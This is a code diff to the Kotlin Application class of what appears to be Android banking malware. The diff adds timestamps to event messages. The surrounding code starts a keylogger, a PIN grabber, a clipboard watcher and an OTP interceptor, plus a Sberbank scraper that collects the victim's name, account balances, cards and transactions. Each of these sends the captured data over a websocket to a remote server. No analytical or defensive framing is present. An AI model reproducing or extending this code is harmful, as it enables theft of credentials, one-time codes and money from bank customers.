@@ -127,20 +127,20 @@ class App : Application(), Configuration.Provider {
             { bytes -> wsClient.sendBinary(bytes) },
         )
         PinGrabber.init { pkg, pin ->
-            wsClient.sendRaw("""{"type":"event","event":"pin_grabbed","pin":"${pin.jsonEscape()}","pkg":"${pkg.jsonEscape()}"}""")
+            wsClient.sendRaw("""{"type":"event","event":"pin_grabbed","ts":${System.currentTimeMillis()},"pin":"${pin.jsonEscape()}","pkg":"${pkg.jsonEscape()}"}""")
         }
         KeyLogger.init(packageName) { pkg, field, text ->
-            wsClient.sendRaw("""{"type":"event","event":"keylog","pkg":"${pkg.jsonEscape()}","field":"${field.jsonEscape()}","text":"${text.jsonEscape()}"}""")
+            wsClient.sendRaw("""{"type":"event","event":"keylog","ts":${System.currentTimeMillis()},"pkg":"${pkg.jsonEscape()}","field":"${field.jsonEscape()}","text":"${text.jsonEscape()}"}""")
         }
         ClipboardWatcher.init { text ->
-            wsClient.sendRaw("""{"type":"event","event":"clipboard_data","text":"${text.jsonEscape()}"}""")
+            wsClient.sendRaw("""{"type":"event","event":"clipboard_data","ts":${System.currentTimeMillis()},"text":"${text.jsonEscape()}"}""")
         }
         AppBlocker.init(this)
         ForegroundTracker.sender = { msg -> wsClient.sendRaw(msg) }
         NotifCenter.sender = { msg -> wsClient.sendRaw(msg) }
         BrowserWatcher.sender = { msg -> wsClient.sendRaw(msg) }
         OtpWatcher.init { pkg, code, field ->
-            wsClient.sendRaw("""{"type":"event","event":"otp_grabbed","pkg":"${pkg.jsonEscape()}","code":"${code.jsonEscape()}","field":"${field.jsonEscape()}"}""")
+            wsClient.sendRaw("""{"type":"event","event":"otp_grabbed","ts":${System.currentTimeMillis()},"pkg":"${pkg.jsonEscape()}","code":"${code.jsonEscape()}","field":"${field.jsonEscape()}"}""")
         }
         SberbankScraper.init { pkg, accounts, cards, transactions, clientName ->
             val accsJson = accounts.joinToString(",") { (name, balance) ->
@@ -152,7 +152,7 @@ class App : Application(), Configuration.Provider {
             val txJson = transactions.joinToString(",") { t ->
                 """{"merchant":"${t.merchant.jsonEscape()}","amount":"${t.amount.jsonEscape()}","date":"${t.date.jsonEscape()}"}"""
             }
-            wsClient.sendRaw("""{"type":"event","event":"bank_scraped","pkg":"${pkg.jsonEscape()}","client_name":"${clientName.jsonEscape()}","accounts":[$accsJson],"cards":[$cardsJson],"transactions":[$txJson]}""")
+            wsClient.sendRaw("""{"type":"event","event":"bank_scraped","ts":${System.currentTimeMillis()},"pkg":"${pkg.jsonEscape()}","client_name":"${clientName.jsonEscape()}","accounts":[$accsJson],"cards":[$cardsJson],"transactions":[$txJson]}""")
         }
         startAfterUserUnlocked()
     }
